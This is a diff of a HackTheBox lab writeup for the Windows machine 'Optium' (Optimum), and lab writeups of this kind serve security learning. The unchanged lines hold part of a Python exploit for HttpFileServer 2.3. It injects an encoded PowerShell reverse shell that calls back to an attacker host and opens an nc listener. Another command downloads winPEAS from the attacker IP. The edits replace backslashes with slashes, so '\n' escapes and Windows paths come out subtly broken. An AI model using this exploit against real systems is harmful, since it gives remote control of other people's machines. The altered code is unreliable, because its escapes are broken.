@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Optium HackTheBox Easy Windows machine writeup covering HttpFileServer 2.3
   exploitation [RCE], System Recognition - Windows Exploit Suggester, and
@@ -31,9 +31,9 @@ layout:
 {% hint style="warning" %}
 **Skills:**
 
-* HttpFileServer 2.3 Exploitation \[RCE]
+* HttpFileServer 2.3 Exploitation /[RCE]
 * System Recognition - Windows Exploit Suggester
-* Windows Server 12 (MS16-032) \[Privilege Escalation]
+* Windows Server 12 (MS16-032) /[Privilege Escalation]
 {% endhint %}
 
 ## Reconnaissance:
@@ -129,7 +129,7 @@ command = f'$client = New-Object System.Net.Sockets.TCPClient("{lhost}",{lport})
 
 # Encode the command in base64 format
 encoded_command = base64.b64encode(command.encode("utf-16le")).decode()
-print("\nEncoded the command in base64 format...")
+print("/nEncoded the command in base64 format...")
 
 # Define the payload to be included in the URL
 payload = f'exec|powershell.exe -ExecutionPolicy Bypass -NoLogo -NonInteractive -NoProfile -WindowStyle Hidden -EncodedCommand {encoded_command}'
@@ -138,10 +138,10 @@ payload = f'exec|powershell.exe -ExecutionPolicy Bypass -NoLogo -NonInteractive 
 encoded_payload = urllib.parse.quote_plus(payload)
 url = f'http://{rhost}:{rport}/?search=%00{{.{encoded_payload}.}}'
 urllib.request.urlopen(url)
-print("\nEncoded the payload and sent a HTTP GET request to the target...")
+print("/nEncoded the payload and sent a HTTP GET request to the target...")
 
 # Print some information
-print("\nPrinting some information for debugging...")
+print("/nPrinting some information for debugging...")
 print("lhost: ", lhost)
 print("lport: ", lport)
 print("rhost: ", rhost)
@@ -149,7 +149,7 @@ print("rport: ", rport)
 print("payload: ", payload)
 
 # Listen for connections
-print("\nListening for connection...")
+print("/nListening for connection...")
 os.system(f'nc -nlvp {lport}')
 ```
 
@@ -177,7 +177,7 @@ We launched the winPEAS tool to perform recognition on the target machine via wi
 
 ```
 Invoke-WebRequest -Uri "http://10.10.14.12/winPEASx64.exe" -OutFile "winPEAS.exe"
-.\winPEAS.exe
+./winPEAS.exe
 ```
 
 <figure><img src="../../../.gitbook/assets/{B96B1BEF-3D88-4DE0-8DF3-1D78B38CB2FD}.png" alt=""><figcaption></figcaption></figure>
